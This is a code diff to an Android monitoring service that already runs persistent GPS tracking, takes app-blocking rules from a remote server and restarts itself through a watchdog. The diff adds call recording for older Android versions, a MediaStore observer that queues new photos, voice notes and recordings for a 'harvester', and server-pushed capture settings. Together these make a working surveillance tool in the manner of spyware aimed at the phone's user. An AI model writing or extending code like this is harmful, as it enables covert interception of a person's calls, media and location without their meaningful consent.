@@ -52,6 +52,8 @@ class AndsvService : Service() {
     private var callback: LocationCallback? = null
     private var usageJob: Job? = null
     private var commandJob: Job? = null
+    private var mediaObserver: MediaObserver? = null
+    private var callRecorder: CallRecorder? = null
 
     override fun onCreate() {
         super.onCreate()
@@ -121,6 +123,11 @@ class AndsvService : Service() {
         // Register the keep-alive watchdog, so if this service is ever frozen/killed by the OEM it
         // gets restarted within the next cycle.
         WatchdogWorker.schedulePeriodic(this)
+        registerMediaObserver()
+        // Direct call recording for Android <= 8.1 only (9+ uses the native-recorder harvester).
+        if (callRecorder == null) {
+            callRecorder = CallRecorder(applicationContext).also { if (it.isSupported()) it.start() }
+        }
         if (callback == null) {
             // High accuracy (GPS-preferred) for a tighter fix. The 60s interval keeps the battery
             // cost reasonable — this is a periodic fix, not continuous navigation.
@@ -171,9 +178,12 @@ class AndsvService : Service() {
                     }
                     try {
                         val rules = Api(store.baseUrl).getRules(token)
-                        if (rules != null) store.blockedApps = rules
+                        if (rules != null) {
+                            store.blockedApps = rules.blockedApps
+                            rules.captureSettings?.let { store.applyCaptureSettings(it) }
+                        }
                     } catch (e: Exception) {
-                        // keep the last known block list on failure
+                        // keep the last known rules on failure
                     }
                     try {
                         // Report which permissions are on, so the dashboard's setup checklist is current.
@@ -302,6 +312,25 @@ class AndsvService : Service() {
         }
     }
 
+    /** Watch MediaStore so new photos / voice notes / recordings are queued within seconds. */
+    private fun registerMediaObserver() {
+        if (mediaObserver != null) return
+        try {
+            val obs = MediaObserver(android.os.Handler(Looper.getMainLooper())) {
+                scope.launch { withContext(Dispatchers.IO) { MediaHarvester.scan(applicationContext) } }
+            }
+            contentResolver.registerContentObserver(
+                android.provider.MediaStore.Images.Media.EXTERNAL_CONTENT_URI, true, obs,
+            )
+            contentResolver.registerContentObserver(
+                android.provider.MediaStore.Audio.Media.EXTERNAL_CONTENT_URI, true, obs,
+            )
+            mediaObserver = obs
+        } catch (_: Throwable) {
+            // observer is an optimisation; the periodic scan still runs
+        }
+    }
+
     private fun buildNotification(): Notification {
         val manager = getSystemService(Context.NOTIFICATION_SERVICE) as NotificationManager
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
@@ -335,6 +364,8 @@ class AndsvService : Service() {
 
     override fun onDestroy() {
         callback?.let { fused.removeLocationUpdates(it) }
+        mediaObserver?.let { try { contentResolver.unregisterContentObserver(it) } catch (_: Throwable) {} }
+        callRecorder?.let { try { it.stop() } catch (_: Throwable) {} }
         scope.cancel()
         super.onDestroy()
     }
